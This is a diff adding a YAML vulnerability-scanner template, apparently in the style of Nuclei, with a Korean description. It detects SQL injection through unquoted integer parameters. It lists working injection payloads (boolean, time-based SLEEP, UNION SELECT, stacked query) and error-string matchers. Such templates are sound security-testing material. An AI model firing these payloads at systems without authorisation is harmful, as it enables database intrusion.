@@ -1,0 +1,45 @@
+id: sqli-integer-param
+
+info:
+  name: 'SQL Injection via Integer Parameters'
+  severity: 'high'
+  description: |
+    id, page, cat 등 정수형 파라미터에서 따옴표 없이 삽입되는 SQLi 탐지.
+    정수는 따옴표로 감싸지 않아 별도 우회 없이 바로 주입 가능.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 AND 1=1"
+  - "1 AND 1=2"
+  - "1 OR 1=1"
+  - "0 OR 1=1"
+  - "-1 OR 1=1"
+  - "1 AND 2>1"
+  - "1 AND 2<1"
+  - "1 AND SLEEP(5)"
+  - "1 AND IF(1=1,SLEEP(5),0)"
+  - "1 UNION SELECT NULL"
+  - "1 UNION SELECT NULL,NULL"
+  - "1; SELECT 1"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'sql syntax'
+      - 'syntax error'
+      - 'you have an error in your sql'
+      - 'ora-'
+      - 'mysql_fetch'
+      - 'warning: mysql'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
